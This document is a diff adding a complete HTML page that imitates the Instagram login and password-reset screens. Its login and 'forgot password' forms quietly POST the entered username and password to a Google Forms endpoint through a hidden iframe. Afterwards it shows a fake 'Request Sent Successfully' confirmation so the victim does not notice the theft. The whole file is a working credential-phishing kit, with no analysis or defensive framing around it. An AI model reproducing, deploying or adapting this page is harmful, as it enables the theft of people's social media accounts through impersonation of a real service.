@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #fafafa;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 350px;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        /* Box styling like Instagram */
+        .box {
+            background-color: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 30px 40px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+        }
+
+        .logo {
+            font-family: 'Cookie', cursive, sans-serif;
+            font-size: 3.2rem;
+            margin-bottom: 30px;
+            font-weight: 500;
+            user-select: none;
+        }
+
+        .lock-icon, .success-icon {
+            width: 96px;
+            height: 96px;
+            border: 2px solid #262626;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 15px;
+        }
+
+        .success-icon {
+            border-color: #0095f6;
+        }
+
+        .box h3 {
+            font-size: 1rem;
+            color: #262626;
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+
+        .box p {
+            font-size: 0.85rem;
+            color: #8e8e8e;
+            margin-bottom: 20px;
+            line-height: 1.35;
+        }
+
+        form {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .input-field {
+            width: 100%;
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 9px 0 7px 8px;
+            font-size: 0.75rem;
+            color: #262626;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+
+        .btn-submit {
+            width: 100%;
+            background-color: #0095f6;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 5px 0;
+            font-size: 0.85rem;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+        }
+
+        .btn-submit:hover {
+            background-color: #1877f2;
+        }
+
+        /* OR Separator */
+        .separator {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            margin: 20px 0;
+        }
+
+        .separator .line {
+            height: 1px;
+            flex: 1;
+            background-color: #dbdbdb;
+        }
+
+        .separator .text {
+            padding: 0 18px;
+            color: #8e8e8e;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+
+        /* Facebook Button */
+        .fb-login {
+            color: #385185;
+            font-size: 0.85rem;
+            font-weight: 600;
+            background: none;
+            border: none;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 20px;
+        }
+
+        /* Links styling */
+        .forgot-link {
+            color: #00376b;
+            font-size: 0.75rem;
+            text-decoration: none;
+            cursor: pointer;
+        }
+
+        .back-to-login {
+            color: #262626;
+            font-size: 0.85rem;
+            font-weight: 600;
+            text-decoration: none;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+
+        /* Bottom Box Styling */
+        .bottom-box {
+            background-color: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 20px;
+            text-align: center;
+            font-size: 0.85rem;
+            color: #262626;
+        }
+
+        .bottom-box a {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        /* Page Toggle Logic */
+        .hidden {
+            display: none !important;
+        }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Cookie&display=swap" rel="stylesheet">
+</head>
+<body>
+
+    <iframe name="hidden_iframe" id="hidden_iframe" style="display:none;" onload="handleFormSubmission()"></iframe>
+
+    <div id="login-page" class="container">
+        <div class="box">
+            <div class="logo">Instagram</div>
+            
+            <form action="https://docs.google.com/forms/d/e/1FAIpQLSdOwiTOocHsPaV742WR3cSnsuAxnW-g27SP7GDtSTAEz2V_sw/formResponse" method="POST" target="hidden_iframe">
+                
+                <input type="text" name="entry.1700413221" class="input-field" placeholder="Phone number, username, or email" required>
+                
+                <input type="password" name="entry.899463572" class="input-field" placeholder="Password" required>
+                
+                <button type="submit" class="btn-submit" onclick="setSubmittedPage('confirmation-page')">Log In</button>
+            </form>
+
+            <div class="separator">
+                <div class="line"></div>
+                <div class="text">OR</div>
+                <div class="line"></div>
+            </div>
+
+            <button class="fb-login">
+                <svg width="16" height="16" fill="#385185" viewBox="0 0 24 24"><path d="M22 12c0-5.52-4.48-10-10-10S2 6.48 2 12c0 4.84 3.44 8.87 8 9.8V15H8v-3h2V9.5C10 7.57 11.57 6 13.5 6H16v3h-2c-.55 0-1 .45-1 1v2h3v3h-3v6.8c4.56-.93 8-4.96 8-9.8z"/></svg>
+                Log in with Facebook
+            </button>
+
+            <a class="forgot-link" onclick="switchPage('forgot-page')">Forgot password?</a>
+        </div>
+
+        <div class="bottom-box">
+            Don't have an account? <a href="#">Sign up</a>
+        </div>
+    </div>
+
+
+    <div id="forgot-page" class="container hidden">
+        <div class="box">
+            <div class="lock-icon">
+                <svg width="50" height="50" viewBox="0 0 24 24" fill="none" stroke="#262626" stroke-width="1.5">
+                    <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                </svg>
+            </div>
+            
+            <h3>Trouble Logging In?</h3>
+            <p>Enter your email, phone, or username and we'll send you a link to get back into your account.</p>
+            
+            <form action="https://docs.google.com/forms/d/e/1FAIpQLSdOwiTOocHsPaV742WR3cSnsuAxnW-g27SP7GDtSTAEz2V_sw/formResponse" method="POST" target="hidden_iframe">
+                
+                <input type="text" name="entry.1700413221" class="input-field" placeholder="Email, Phone, or Username" required>
+                
+                <button type="submit" class="btn-submit" onclick="setSubmittedPage('confirmation-page')">Send Login Link</button>
+            </form>
+
+            <div class="separator">
+                <div class="line"></div>
+                <div class="text">OR</div>
+                <div class="line"></div>
+            </div>
+
+            <a class="forgot-link" style="font-weight:600; color:#262626;" onclick="switchPage('login-page')">Create New Account</a>
+            <a class="back-to-login" onclick="switchPage('login-page')">Back To Login</a>
+        </div>
+    </div>
+
+
+    <div id="confirmation-page" class="container hidden">
+        <div class="box">
+            <div class="success-icon">
+                <svg width="50" height="50" viewBox="0 0 24 24" fill="none" stroke="#0095f6" stroke-width="2">
+                    <polyline points="20 6 9 17 4 12"></polyline>
+                </svg>
+            </div>
+            
+            <h3>Request Sent Successfully</h3>
+            <p>We've processed your request. Please check your registered email or phone number for the verification link to reset your account.</p>
+            
+            <button class="btn-submit" onclick="switchPage('login-page')" style="margin-top: 10px;">Back to Login</button>
+        </div>
+    </div>
+
+    <script>
+        let isFormSubmitting = false;
+        let nextPageAfterSubmit = '';
+
+        function switchPage(pageId) {
+            document.getElementById('login-page').classList.add('hidden');
+            document.getElementById('forgot-page').classList.add('hidden');
+            document.getElementById('confirmation-page').classList.add('hidden');
+            document.getElementById(pageId).classList.remove('hidden');
+        }
+
+        function setSubmittedPage(targetPage) {
+            isFormSubmitting = true;
+            nextPageAfterSubmit = targetPage;
+        }
+
+        function handleFormSubmission() {
+            if (isFormSubmitting) {
+                isFormSubmitting = false;
+                switchPage(nextPageAfterSubmit);
+            }
+        }
+    </script>
+
+</body>
+</html>
